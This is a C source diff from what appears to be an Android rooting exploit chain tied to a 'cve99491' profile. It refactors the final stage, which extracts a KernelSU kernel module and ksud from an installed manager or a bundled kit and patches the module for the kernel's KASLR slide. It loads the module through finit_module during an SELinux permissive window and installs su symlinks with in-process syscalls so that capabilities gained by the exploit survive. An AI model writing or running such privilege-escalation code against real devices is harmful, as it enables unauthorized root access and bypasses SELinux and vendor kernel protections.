-                snprintf(apk, sizeof apk, "%s/%s/base.apk", base,
-                         c->d_name);
-                if (access(apk, R_OK) == 0) {
-                    snprintf(out, cap, "%s", apk);
-                    closedir(d);
-                    closedir(app);
-                    return 0;
-                }
+            if (strncmp(c->d_name, prof->ksu_manager, n) != 0 ||
+                (c->d_name[n] != '-' && c->d_name[n] != 0))
+                continue;
+            snprintf(apk, sizeof apk, "%s/%s/base.apk", base, c->d_name);
+            if (access(apk, R_OK) == 0) {
+                printf("[glob] apk=%s\n", apk);
+                snprintf(out, cap, "%s", apk);
+                closedir(d);
+                closedir(app);
+                return 0;
             }
+            printf("[glob] access %s: %s\n", apk, strerror(errno));
         }
         closedir(d);
     }
@@ -284,234 +945,583 @@ static int find_manager_apk(char *out, size_t cap)
     return -1;
 }
 
-/* Make /data/adb/ksud available and executable (ksu_file label). */
-static int ensure_ksud(void)
+/* Shell fallback: `pm path <manager>` (kept until device-verified). */
+static int pm_shell_apk_path(const struct cve99491_profile *prof, char *out,
+                             size_t cap)
 {
-    char apk[512] = "", lib[600];
-    char *slash;
+    char cmd[192], buf[1024];
+    char *p;
 
-    if (file_size(KSU_KSud) > 0) {
-        (void)set_ksu_label(KSU_KSud);
+    {
+        char qmgr[256];
+
+        if (sh_quote(prof->ksu_manager, qmgr, sizeof(qmgr)) != 0)
+            return -1;
+        snprintf(cmd, sizeof(cmd), "pm path %s", qmgr);
+    }
+    {
+        int rr = run_sh(cmd, buf, sizeof(buf), 8000);
+
+        printf("[pm] cmd=\"%s\" rc=%d out=\"%.160s\"\n", cmd, rr, buf);
+        if (rr != 0)
+            return -1;
+    }
+    p = strstr(buf, "package:");
+    if (!p) {
+        printf("[pm] no package: in output\n");
+        return -1;
+    }
+    p += 8;
+    p[strcspn(p, "\r\n")] = 0;
+    if (!*p || strlen(p) >= cap) {
+        printf("[pm] bad path len=%d\n", (int)strlen(p));
+        return -1;
+    }
+    snprintf(out, cap, "%s", p);
+    {
+        int ok = access(out, R_OK);
+
+        printf("[pm] path=\"%s\" access=%d errno=%d\n", out, ok, errno);
+        return ok == 0 ? 0 : -1;
+    }
+}
+
+/* 0 = package binder, 1 = pm, 2 = /data/app glob, 3 = app env; -1 = none. */
+static int manager_apk_path(const struct cve99491_profile *prof, char *out,
+                            size_t cap, int *source)
+{
+    struct pm_diag diag = { "none", "not attempted" };
+    int backend = pm_backend_from_env();
+
+    *source = 3;
+    if (env_manager_apk(prof->ksu_manager, out, cap) == 0)
+        return 0;
+    *source = 1;
+    if (backend == PM_BACKEND_BINDER) {
+        if (pm_binder_apk_path(prof, out, cap, &diag) == 0) {
+            *source = 0;
+            return 0;
+        }
+        printf("[!] pm-binder failed at %s: %s; falling back to pm path\n",
+               diag.step, diag.detail);
+    }
+    if (pm_shell_apk_path(prof, out, cap) == 0)
+        return 0;
+    printf("[!] pm path failed; falling back to /data/app glob "
+           "(depends on the ROM app layout)\n");
+    if (find_manager_apk(prof, out, cap) == 0) {
+        *source = 2;
         return 0;
     }
-    if (find_manager_apk(apk, sizeof apk) != 0) {
-        printf("[-] ksu: no manager apk and no %s\n", KSU_KSud);
-        return -1;
+    return -1;
+}
+
+struct ksu_cache {
+    const struct cve99491_profile *prof;
+    const char *work;
+    int prebuilt;
+    char apk[512];
+    char mgr[64];
+    char rel[128];
+    char kmi[32];
+    char ver[64];
+    char key[512];
+    char dir[192];
+    char ksud[224];
+    char ko[224];
+    char key_path[224];
+    char prebuilt_ko[224];
+    char prebuilt_ksud[224];
+};
+
+static int ksu_cache_release(struct ksu_cache *c)
+{
+    struct utsname u;
+    const char *android;
+    const char *dot;
+
+    if (uname(&u) != 0)
+        return -ENOSYS;
+    snprintf(c->rel, sizeof(c->rel), "%s", u.release);
+    android = strstr(c->rel, "-android");
+    dot = strchr(c->rel, '.');
+    if (!android || !dot)
+        return -EINVAL;
+    snprintf(c->kmi, sizeof(c->kmi), "android%d-%d.%d",
+             atoi(android + 8), atoi(c->rel), atoi(dot + 1));
+    return 0;
+}
+
+static int ksu_cache_manager(struct ksu_cache *c)
+{
+    int src = 0;
+
+    if (manager_apk_path(c->prof, c->apk, sizeof(c->apk), &src) != 0)
+        return -ENOENT;
+    if (src == 2)
+        snprintf(c->mgr, sizeof(c->mgr), "glob");
+    else if (src == 3)
+        snprintf(c->mgr, sizeof(c->mgr), "env");
+    else
+        snprintf(c->mgr, sizeof(c->mgr), "%s", c->prof->ksu_manager);
+    printf("[ksu] manager apk via %s: %s\n",
+           src == 0 ? "package-binder" : src == 1 ? "pm" :
+           src == 2 ? "glob" : "env", c->apk);
+    return 0;
+}
+
+static void ksu_cache_paths(struct ksu_cache *c)
+{
+    char ko_name[96];
+
+    ksu_module_ko(c->prof, ko_name, sizeof(ko_name));
+    snprintf(c->dir, sizeof(c->dir), "%s/cache", c->prof->ksu_workdir);
+    snprintf(c->ksud, sizeof(c->ksud), "%s/%s", c->dir,
+             c->prof->ksu_ksud_name);
+    snprintf(c->ko, sizeof(c->ko), "%s/%s", c->dir, ko_name);
+    snprintf(c->key_path, sizeof(c->key_path), "%s/key", c->dir);
+    mkdir(c->dir, 0755);
+    (void)chmod(c->dir, 0777);
+}
+
+static void ksu_cache_key(struct ksu_cache *c)
+{
+    struct stat st;
+    char stamp[64] = "unknown";
+    char out[256];
+    char cmd[192];
+
+    if (stat(c->apk, &st) == 0)
+        snprintf(stamp, sizeof(stamp), "%lld-%lld",
+                 (long long)st.st_size, (long long)st.st_mtime);
+    snprintf(c->ver, sizeof(c->ver), "unknown");
+    if (strcmp(c->mgr, "glob") != 0) {
+        char qmgr[256];
+
+        if (sh_quote(c->mgr, qmgr, sizeof(qmgr)) != 0)
+            return;
+        snprintf(cmd, sizeof(cmd),
+                 "dumpsys package %s 2>/dev/null | "
+                 "sed -n 's/.*versionName=//p' | head -1", qmgr);
+        if (run_sh(cmd, out, sizeof(out), 8000) == 0) {
+            out[strcspn(out, "\r\n")] = 0;
+            if (out[0])
+                snprintf(c->ver, sizeof(c->ver), "%s", out);
+        }
     }
-    snprintf(lib, sizeof lib, "%s", apk);
+    snprintf(c->key, sizeof(c->key), "%s|%s|%s|%s",
+             c->apk, stamp, c->rel, c->kmi);
+}
+
+static int ksu_cache_match(const struct ksu_cache *c)
+{
+    char saved[512] = "";
+    FILE *f = fopen(c->key_path, "r");
+
+    if (f) {
+        if (fgets(saved, sizeof(saved), f))
+            saved[strcspn(saved, "\r\n")] = 0;
+        fclose(f);
+    }
+    return !strcmp(saved, c->key) && file_size(c->ko) > 0 &&
+           access(c->ksud, X_OK) == 0;
+}
+
+static int ksu_cache_lib(const struct ksu_cache *c, char *lib, size_t size)
+{
+    char *slash;
+
+    snprintf(lib, size, "%s", c->apk);
     slash = strrchr(lib, '/');
     if (!slash)
-        return -1;
+        return -EINVAL;
     *slash = 0;
-    strncat(lib, "/lib/arm64-v8a/libksud.so",
-            sizeof lib - strlen(lib) - 1);
-    if (access(lib, R_OK) != 0) {
-        printf("[-] ksu: %s missing\n", lib);
-        return -1;
-    }
-    if (copy_file(lib, KSU_KSud, 0755) != 0) {
-        printf("[-] ksu: cannot copy %s\n", lib);
-        return -1;
-    }
-    return set_ksu_label(KSU_KSud);
+    strncat(lib, "/", size - strlen(lib) - 1);
+    strncat(lib, c->prof->ksu_lib_subpath, size - strlen(lib) - 1);
+    if (access(lib, R_OK) == 0)
+        return 0;
+    snprintf(lib, size, "%s", c->apk);
+    slash = strrchr(lib, '/');
+    if (!slash)
+        return -EINVAL;
+    *slash = 0;
+    strncat(lib, "/", size - strlen(lib) - 1);
+    strncat(lib, c->prof->ksu_lib_subpath_v8a, size - strlen(lib) - 1);
+    return access(lib, R_OK) == 0 ? 0 : -EACCES;
 }
 
-/* Extract the android13-5.15 module from the manager via ksud. */
-static int extract_module(char *out, size_t cap)
+static int ksu_cache_store_key(const struct ksu_cache *c)
 {
-    char rel[128] = "", kmi[32], path[600];
+    char tmp[224];
+    FILE *f;
+    int ok;
 
-    kernel_release(rel, sizeof rel);
+    snprintf(tmp, sizeof(tmp), "%s.tmp", c->key_path);
+    f = fopen(tmp, "w");
+    if (!f)
+        return -EIO;
+    ok = fprintf(f, "%s\n", c->key) > 0;
+    if (fclose(f) != 0)
+        ok = 0;
+    if (ok && rename(tmp, c->key_path) == 0)
+        return 0;
+    unlink(tmp);
+    return -EIO;
+}
+
+static int ksu_cache_extract(struct ksu_cache *c)
+{
+    char lib[600], mod[128], out[1024];
+    char ko_name[96];
+    char *av[6];
+    int err;
+
+    err = ksu_cache_lib(c, lib, sizeof(lib));
+    if (err) {
+        printf("[-] ksu: no readable manager lib (%s)\n", c->apk);
+        return err;
+    }
+    printf("[ksu] cache miss manager=%s ver=%s\n", c->mgr, c->ver);
+    /* A cache left by the root child is root-owned; unlink it so a shell
+     * pre-cache can recreate it. */
+    unlink(c->ksud);
+    if (copy_file(lib, c->ksud, 0755)) {
+        printf("[-] ksu: cannot copy %s errno=%d\n", lib, errno);
+        return -EACCES;
+    }
+    unlink(c->ko);
+    ksu_module_ko(c->prof, ko_name, sizeof(ko_name));
+    snprintf(mod, sizeof(mod), "%s_%s", c->kmi, ko_name);
+    av[0] = c->ksud;
+    av[1] = (char *)"debug";
+    av[2] = (char *)"extract-binary";
+    av[3] = mod;
+    av[4] = c->ko;
+    av[5] = NULL;
+    printf("[ksu] extract %s (%s)\n", mod, c->apk);
     {
-        const char *ap = strstr(rel, "-android");
-        const char *dot = strchr(rel, '.');
-        int andr, maj, min;
+        int rr = run_capture(av, out, sizeof(out), 30000);
+        long sz = file_size(c->ko);
 
-        if (!ap || !dot) {
-            printf("[-] ksu: bad release %s\n", rel);
-            return -1;
+        if (rr || sz <= 0) {
+            printf("[-] ksu: ksud extract failed (rc=%d size=%ld): %s\n",
+                   rr, sz, out);
+            unlink(c->ko);
+            return -EIO;
         }
-        andr = atoi(ap + 8);
-        maj = atoi(rel);
-        min = atoi(dot + 1);
-        snprintf(kmi, sizeof kmi, "android%d-%d.%d", andr, maj, min);
     }
-    if (ensure_ksud() != 0)
-        return -1;
-    snprintf(path, sizeof path, "%s/kernelsu.ko", KSU_WORKDIR);
-    {
-        char mod[64], outb[512];
-        char *av[6];
-
-        snprintf(mod, sizeof mod, "%s_kernelsu.ko", kmi);
-        av[0] = KSU_KSud;
-        av[1] = (char *)"debug";
-        av[2] = (char *)"extract-binary";
-        av[3] = mod;
-        av[4] = path;
-        av[5] = NULL;
-        printf("[ksu] extract %s\n", mod);
-        if (run_capture(av, outb, sizeof outb, 30000) != 0 ||
-            file_size(path) <= 0) {
-            printf("[-] ksu: extract failed: %s\n", outb);
-            return -1;
-        }
+    if (ksu_cache_store_key(c)) {
+        printf("[ksu] cache store skipped\n");
+        return 0;
     }
-    snprintf(out, cap, "%s", path);
+    printf("[ksu] cache stored manager=%s ver=%s\n", c->mgr, c->ver);
     return 0;
 }
 
-/* Patch the module for this boot's slide into /data/local/tmp without
- * loading it.  Used by the AVC endgame: the loader's fsuid is zeroed
- * later, so it can no longer create the temporary file in that
- * directory; it only re-opens the finished file. */
-int ksu_preprepare_module(unsigned long long slide, const char *syms_path)
+static int ksu_cache_ensure(struct ksu_cache *c)
 {
-    char ko[256], rel[128] = "", sslide[32];
-    char *av[7];
-
-    if (!syms_path || !*syms_path)
-        syms_path = KSU_SYMS_DEFAULT;
-    if (file_size(KSU_KO_DEFAULT) > 0) {
-        snprintf(ko, sizeof ko, "%s", KSU_KO_DEFAULT);
-    } else if (extract_module(ko, sizeof ko) != 0) {
-        return -1;
+    /* An app-bundled kit is already the exact ko/ksud pair we must load. */
+    if (c->prebuilt) {
+        printf("[ksu] using app-bundled ko/ksud (no manager extraction)\n");
+        return 0;
     }
-    kernel_release(rel, sizeof rel);
-    snprintf(sslide, sizeof sslide, "%#llx", slide);
-    av[0] = (char *)"ko_patch";
-    av[1] = ko;
-    av[2] = (char *)KSU_KO_PATCHED;
-    av[3] = (char *)syms_path;
-    av[4] = sslide;
-    av[5] = rel;
-    av[6] = NULL;
-    printf("[ksu] preprepare ko_patch slide=%s release=%s\n", sslide, rel);
-    if (ko_patch_cli(6, av) != 0 || file_size(KSU_KO_PATCHED) <= 0) {
-        printf("[-] ksu: preprepare patch failed\n");
-        return -1;
+    if (ksu_cache_match(c)) {
+        printf("[ksu] cache hit manager=%s ver=%s\n", c->mgr, c->ver);
+        return 0;
+    }
+    return ksu_cache_extract(c);
+}
+
+static int ksu_cache_init(struct ksu_cache *c)
+{
+    int err;
+
+    mkdir(c->work, 0755);
+    err = ksu_cache_release(c);
+    if (err) {
+        printf("[-] ksu: bad release\n");
+        return err;
+    }
+
+    /*
+     * App-bundled kit wins over whatever KernelSU manager happens to be installed.
+     * This is what lets the mainline v3.3.2 Samsung-adapted ko/ksud be used without
+     * flashing or replacing the manager APK (whose embedded ko is upstream and
+     * would patch sys_call_table directly on RKP).
+     */
+    snprintf(c->prebuilt_ko, sizeof(c->prebuilt_ko), "%s/prebuilt/kernelsu.ko", c->work);
+    snprintf(c->prebuilt_ksud, sizeof(c->prebuilt_ksud), "%s/prebuilt/ksud", c->work);
+    if (file_size(c->prebuilt_ko) > 0 && access(c->prebuilt_ksud, X_OK) == 0) {
+        c->prebuilt = 1;
+        snprintf(c->ksud, sizeof(c->ksud), "%s", c->prebuilt_ksud);
+        snprintf(c->ko, sizeof(c->ko), "%s", c->prebuilt_ko);
+        snprintf(c->mgr, sizeof(c->mgr), "prebuilt");
+        snprintf(c->ver, sizeof(c->ver), "bundled-v332-samsung");
+        printf("[ksu] app-bundled ko=%s ksud=%s\n", c->prebuilt_ko, c->prebuilt_ksud);
+        return 0;
+    }
+
+    err = ksu_cache_manager(c);
+    if (err) {
+        printf("[-] ksu: no installed manager\n");
+        return err;
+    }
+    ksu_cache_paths(c);
+    ksu_cache_key(c);
+    return 0;
+}
+
+static int ksu_link_or_copy(const char *src, const char *dst, mode_t mode)
+{
+    unlink(dst);
+    if (link(src, dst) == 0)
+        return 0;
+    return copy_file(src, dst, mode);
+}
+
+static int ksu_stage_ksud(const struct ksu_cache *c, const char *work)
+{
+    char ksud[224];
+
+    snprintf(ksud, sizeof(ksud), "%s/%s", work,
+             c->prof->ksu_ksud_name);
+    if (ksu_link_or_copy(c->ksud, ksud, 0755)) {
+        printf("[-] ksu: cannot stage ksud\n");
+        return -EIO;
     }
     return 0;
 }
 
-/* finit_module the module the parent patched for this boot. */
-static int ksu_load_module(void)
+int ksu_cache_prepare(const struct cve99491_profile *prof)
 {
-    int fd;
+    struct ksu_cache c = { .prof = prof, .work = prof->ksu_workdir };
+    int err;
 
-    if (file_size(KSU_KO_PATCHED) <= 0) {
-        printf("[-] ksu: %s missing\n", KSU_KO_PATCHED);
-        return -1;
+    err = ksu_cache_init(&c);
+    if (err)
+        return err;
+    return ksu_cache_ensure(&c);
+}
+
+static int ksu_load_module_at(const struct cve99491_profile *prof,
+                              const char *work, unsigned long long slide,
+                              const char *syms)
+{
+    struct ksu_cache c = { .prof = prof, .work = work };
+    char patched[224], sslide[32];
+    char *pav[7];
+    int fd, err;
+    long rc;
+
+    err = ksu_cache_init(&c);
+    if (err)
+        return err;
+    err = ksu_cache_ensure(&c);
+    if (err)
+        return err;
+    err = ksu_stage_ksud(&c, work);
+    if (err)
+        return err;
+    /* A preloaded module makes finit_module fail with EEXIST; ksud still
+     * has to be staged for the userspace install. */
+    if (module_live(prof)) {
+        printf("[ksu] module already live\n");
+        return 0;
     }
-    /* The parent patched the module while its fsuid still owned
-     * /data/local/tmp; this process runs with fsuid 0 and cannot create
-     * the temporary file there.  The permissive window is already open,
-     * so the ksu_file label is not needed. */
-    printf("[ksu] permissive: skipping ksu_file label\n");
-    ksu_sync();
-    fd = open(KSU_KO_PATCHED, O_RDONLY | O_CLOEXEC);
+    snprintf(patched, sizeof(patched), "%s/ksu-patched.ko", work);
+    snprintf(sslide, sizeof(sslide), "%#llx", slide);
+    pav[0] = (char *)"ko_patch";
+    pav[1] = c.ko;
+    pav[2] = patched;
+    pav[3] = (char *)syms;
+    pav[4] = sslide;
+    pav[5] = c.rel;
+    pav[6] = NULL;
+    printf("[ksu] ko_patch slide=%s release=%s\n", sslide, c.rel);
+    if (ko_patch_cli(6, pav) || file_size(patched) <= 0) {
+        printf("[-] ksu: ko_patch failed\n");
+        return -EIO;
+    }
+    fd = open(patched, O_RDONLY | O_CLOEXEC);
     if (fd < 0)
-        return -1;
+        return -errno;
     errno = 0;
-    {
-        long rc = syscall(SYS_finit_module, fd, "allow_shell=1", 0);
-        int fe = errno;
-        int enf;
-
-        close(fd);
-        /* Close the window immediately, before any logging or
-         * userspace work. */
-        write_text_file("/sys/fs/selinux/enforce", "1");
-        enf = read_int_file("/sys/fs/selinux/enforce");
-        printf("[ksu] finit_module=%ld errno=%d enforce=%d\n", rc, fe,
-               enf);
-        ksu_sync();
-        if (rc != 0)
-            return -1;
-    }
-    return 0;
-}
-
-static int ksu_grant_root(void)
-{
-    int fd = -1;
-    long rc, g;
-
-    errno = 0;
-    rc = syscall(SYS_reboot, KSU_MAGIC1, KSU_MAGIC2, 0, &fd);
-    printf("[ksu] GRANT_ROOT fd: rc=%ld errno=%d fd=%d\n", rc, errno, fd);
-    if (fd < 0)
-        return -1;
-    errno = 0;
-    g = ioctl(fd, KSU_IOCTL_GRANT_ROOT, 0);
-    printf("[ksu] GRANT_ROOT ioctl: rc=%ld errno=%d\n", g, errno);
+    rc = syscall(SYS_finit_module, fd, KSU_ALLOW_SHELL_ARGS, 0);
+    err = errno;
     close(fd);
-    return (int)g;
+    printf("[ksu] finit_module=%ld errno=%d\n", rc, err);
+    return rc == 0 ? 0 : -(err ? err : EIO);
 }
 
-/* Install the ksud userspace and enable shell su compatibility. */
-static int ksu_install_userspace(void)
+/* mkdir -p in-process.  run_sh() would fork+exec /system/bin/sh; on the
+ * cap-only route the loader keeps cap_effective only as long as it does
+ * NOT exec (uid stays the shell uid, so exec recomputes caps to zero).
+ * Every filesystem step below therefore stays in this process. */
+static int ksu_mkdir_p(const char *path, mode_t mode)
 {
-    static const char *const install[] = { KSU_KSud, "install", NULL };
-    char out[1024];
-    int fails = 0;
+    char buf[512];
+    size_t n = strlen(path);
+    char *p;
+    int rc = 0;
 
-    (void)mkdir("/data/adb/ksu", 0700);
-    (void)mkdir("/data/adb/ksu/bin", 0700);
-    (void)mkdir("/data/adb/modules", 0700);
-    if (ensure_ksud() != 0)
+    if (n == 0 || n >= sizeof(buf))
         return -1;
-    (void)chmod(KSU_KSud, 0755);
-    (void)unlink("/data/adb/ksu/bin/su");
-    (void)unlink("/data/adb/ksu/bin/ksud");
-    (void)symlink(KSU_KSud, "/data/adb/ksu/bin/su");
-    (void)symlink(KSU_KSud, "/data/adb/ksu/bin/ksud");
-    printf("[ksu] stage: %s install\n", KSU_KSud);
-    if (run_capture((char *const *)install, out, sizeof out, 60000) != 0) {
-        printf("[!] ksu: install rc!=0: %s\n", out);
+    memcpy(buf, path, n + 1);
+    for (p = buf + 1; *p; p++) {
+        if (*p != '/')
+            continue;
+        *p = '\0';
+        if (mkdir(buf, mode) != 0 && errno != EEXIST)
+            rc = -1;
+        *p = '/';
+    }
+    if (mkdir(buf, mode) != 0 && errno != EEXIST)
+        rc = -1;
+    return rc;
+}
+
+/* ln -sf in-process: replace an existing symlink atomically enough for a
+ * tmpfs/data path.  EEXIST on symlink() means a stale link is in place. */
+static int ksu_symlink_force(const char *target, const char *linkpath)
+{
+    if (unlink(linkpath) != 0 && errno != ENOENT)
+        return -1;
+    return symlink(target, linkpath);
+}
+
+/* Install the ksud userspace while still permissive and uid 0.
+ *
+ * All operations are in-process syscalls (copy_file/mkdir/chmod/symlink) so
+ * the loader's full cap set survives.  The old `ksud install` / `feature set`
+ * steps fork+exec /system/bin/sh, which drops effective caps on the cap-only
+ * path and cannot traverse /data/adb (0700 root:root); they only set manager
+ * policy and are not needed by the kernel magic-su path, so they are skipped
+ * entirely — no red "failed" lines, no wasted exec. */
+static int ksu_install_userspace(const struct cve99491_profile *prof,
+                                 const char *work)
+{
+    char src[512];
+    int fails = 0;
+    char link[512];
+
+    snprintf(src, sizeof(src), "%s/%s", work, prof->ksu_ksud_name);
+
+    /* Core userspace installation — in-process, caps preserved. */
+    printf("[ksu] syscall: cp '%s' '%s'\n", src, prof->ksu_ksud_path);
+    if (copy_file(src, prof->ksu_ksud_path, 0755) != 0) {
+        printf("[!] syscall rc!=0: cp errno=%d\n", errno);
         fails++;
     }
-    /* su_compat/shell_su_adb_only are not needed here: allow_shell=1
-     * at load plus GRANT_ROOT already give adb shell a uid-0 su.  The
-     * exec'd ksud only inherits cap_bset, so the ksuctl would fail with
-     * EPERM anyway. */
-    if (ksu_grant_root() != 0)
-        printf("[!] ksu: GRANT_ROOT failed\n");
+    printf("[ksu] syscall: mkdir -p '%s' '%s'\n",
+           prof->ksu_ksu_bin_dir, prof->ksu_modules_dir);
+    if (ksu_mkdir_p(prof->ksu_ksu_bin_dir, 0755) != 0 ||
+        ksu_mkdir_p(prof->ksu_modules_dir, 0755) != 0) {
+        printf("[!] syscall rc!=0: mkdir errno=%d\n", errno);
+        fails++;
+    }
+    printf("[ksu] syscall: chmod 755 '%s'\n", prof->ksu_ksud_path);
+    if (chmod(prof->ksu_ksud_path, 0755) != 0) {
+        printf("[!] syscall rc!=0: chmod errno=%d\n", errno);
+        fails++;
+    }
+    snprintf(link, sizeof link, "%s/su", prof->ksu_ksu_bin_dir);
+    printf("[ksu] syscall: ln -sf '%s' '%s'\n", prof->ksu_ksud_path, link);
+    if (ksu_symlink_force(prof->ksu_ksud_path, link) != 0) {
+        printf("[!] syscall rc!=0: ln su errno=%d\n", errno);
+        fails++;
+    }
+    snprintf(link, sizeof link, "%s/ksud", prof->ksu_ksu_bin_dir);
+    printf("[ksu] syscall: ln -sf '%s' '%s'\n", prof->ksu_ksud_path, link);
+    if (ksu_symlink_force(prof->ksu_ksud_path, link) != 0) {
+        printf("[!] syscall rc!=0: ln ksud errno=%d\n", errno);
+        fails++;
+    }
+
     return fails;
 }
 
-int ksu_boot_inline(unsigned long long slide, const char *syms_path)
+static void ksu_disable_modules(const struct cve99491_profile *prof)
+{
+    const char *v = getenv("CVE99491_KSU_DISABLE_MODULES");
+    struct dirent *ent;
+    DIR *dir;
+    int n = 0;
+
+    if (!v || strcmp(v, "1") != 0)
+        return;
+    dir = opendir(prof->ksu_modules_dir);
+    if (!dir)
+        return;
+    while ((ent = readdir(dir)) != NULL) {
+        char path[512];
+        int fd;
+
+        if (!strcmp(ent->d_name, ".") || !strcmp(ent->d_name, ".."))
+            continue;
+        snprintf(path, sizeof(path), "%s/%s/disable", prof->ksu_modules_dir,
+                 ent->d_name);
+        fd = open(path, O_CREAT | O_WRONLY, 0666);
+        if (fd < 0)
+            continue;
+        close(fd);
+        n++;
+    }
+    closedir(dir);
+    printf("[ksu] disabled %d modules\n", n);
+}
+
+int ksu_load_main(const struct cve99491_profile *prof)
+{
+    const char *sv = getenv("CVE99491_SLIDE");
+    const char *syms = getenv("CVE99491_SYMS");
+    const char *su = getenv("CVE99491_KSU_SU_COMPAT");
+    const char *adb = getenv("CVE99491_KSU_SHELL_ADB_ONLY");
+    struct ksu_features feat = {
+        .su_compat = (su && *su) ? !!atoi(su) : 1,
+        .shell_adb_only = (adb && *adb) ? !!atoi(adb) : 0,
+    };
+    unsigned long long slide = sv ? strtoull(sv, NULL, 0) : 0;
+    int rc = ksu_boot_inline(prof, &feat, slide, syms);
+
+    /* This forked child is the process whose stdout adb captures; emit the
+     * matrix marker here as well as in the parent, so a parent-side stdout
+     * loss cannot hide a successful no-tracefs loader. */
+    if (rc == 0) {
+        printf("[+] ksu ready\n");
+        fflush(stdout);
+    }
+    return rc == 0 ? 0 : 1;
+}
+
+int ksu_boot_inline(const struct cve99491_profile *prof,
+                    const struct ksu_features *feat,
+                    unsigned long long slide, const char *syms_path)
 {
     int fails;
+    char defsyms[512];
 
-    setvbuf(stdout, NULL, _IONBF, 0);
-    if (!syms_path || !*syms_path)
-        syms_path = KSU_SYMS_DEFAULT;
-    printf("[ksu] inline uid=%u euid=%u slide=%#llx syms=%s enforce=%d\n",
-           (unsigned)getuid(), (unsigned)geteuid(), slide, syms_path,
-           read_int_file("/sys/fs/selinux/enforce"));
-    ksu_sync();
-    if (!module_live()) {
-        if (ksu_load_module() != 0 || !module_live()) {
-            printf("[-] ksu: module load failed\n");
-            write_text_file("/sys/fs/selinux/enforce", "1");
-            printf("[ksu] enforcing restored: %d\n",
-                   read_int_file("/sys/fs/selinux/enforce"));
-            return -1;
-        }
-        /* The permissive window only has to cover finit_module; the
-         * remaining steps are kernel ioctls plus the ksu domain. */
-        write_text_file("/sys/fs/selinux/enforce", "1");
-        printf("[ksu] enforcing restored after finit_module: %d\n",
-               read_int_file("/sys/fs/selinux/enforce"));
-    } else {
-        printf("[ksu] kernelsu already live, skipping finit_module\n");
-        write_text_file("/sys/fs/selinux/enforce", "1");
+    (void)feat; /* manager policy steps dropped; kept for ABI stability */
+
+    if (!syms_path || !*syms_path) {
+        ksu_default_syms(prof, defsyms, sizeof defsyms);
+        syms_path = defsyms;
     }
-    printf("[ksu] module live\n");
-    fails = ksu_install_userspace();
+    mkdir(prof->ksu_workdir, 0755);
+    if (read_int_file("/sys/fs/selinux/enforce") != 0) {
+        printf("[-] ksu: SELinux is not permissive\n");
+        return -1;
+    }
+    if (ksu_load_module_at(prof, prof->ksu_workdir, slide, syms_path) != 0 ||
+        !module_live(prof)) {
+        write_text_file("/sys/fs/selinux/enforce", "1");
+        printf("[-] ksu: module load failed, enforce=%d\n",
+               read_int_file("/sys/fs/selinux/enforce"));
+        return -1;
+    }
+    ksu_disable_modules(prof);
+    fails = ksu_install_userspace(prof, prof->ksu_workdir);
     write_text_file("/sys/fs/selinux/enforce", "1");
-    printf("[ksu] userspace failures=%d module=%d enforce=%d\n", fails,
-           module_live(), read_int_file("/sys/fs/selinux/enforce"));
+    printf("[ksu] module live, userspace failures=%d enforce=%d\n", fails,
+           read_int_file("/sys/fs/selinux/enforce"));
     return fails == 0 ? 0 : -1;
 }
